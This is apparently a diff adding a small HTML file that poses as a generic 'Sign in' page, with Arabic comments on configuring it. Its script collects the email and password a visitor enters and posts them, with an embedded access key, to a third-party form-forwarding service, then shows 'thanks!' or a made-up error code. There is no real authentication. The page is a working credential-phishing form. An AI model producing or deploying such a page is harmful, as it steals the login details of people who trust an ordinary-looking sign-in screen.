@@ -1,0 +1,72 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>Sign in</title>
+</head>
+<body>
+
+    <h2>sign in here:</h2>
+
+    <form id="myForm">
+        <!-- ضع مفتاح الربط (Access Key) هنا مكان الكلمة دي -->
+        <input type="hidden" name="access_key" value="812d76fb-19ee-4237-9f99-39022d16ad8a">
+
+        <label for="name">E-mail address:</label><br>
+        <input type="text" id="name" name="name" required><br><br>
+
+        <label for="answer">password:</label><br>
+        <textarea id="answer" name="answer" rows="5" cols="40" placeholder="password" required></textarea><br><br>
+
+        <button type="submit" id="submitBtn">sign in!</button>
+    </form>
+
+    <!-- مكان ظهور رسالة التأكيد -->
+    <p id="result" style="font-weight: bold; margin-top: 15px;"></p>
+
+    <script>
+        const form = document.getElementById('myForm');
+        const result = document.getElementById('result');
+        const btn = document.getElementById('submitBtn');
+
+        form.addEventListener('submit', function(e) {
+            e.preventDefault(); // يمنع انتقال الصفحة وظهور خطأ 405
+            btn.disabled = true;
+            btn.innerText = "signing in...";
+
+            const formData = new FormData(form);
+            const object = Object.fromEntries(formData);
+            const json = JSON.stringify(object);
+
+            fetch('https://web3forms.com', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                    'Accept': 'application/json'
+                },
+                body: json
+            })
+            .then(async (response) => {
+                let json = await response.json();
+                if (response.status == 200) {
+                    result.style.color = "green";
+                    result.innerHTML = "thanks!";
+                    form.reset();
+                } else {
+                    result.style.color = "red";
+                    result.innerHTML = "Eror=8038 " + json.message;
+                }
+            })
+            .catch(error => {
+                result.style.color = "red";
+                result.innerHTML = "no internet connection";
+            })
+            .finally(() => {
+                btn.disabled = false;
+                btn.innerText = "sign in!";
+            });
+        });
+    </script>
+
+</body>
+</html>
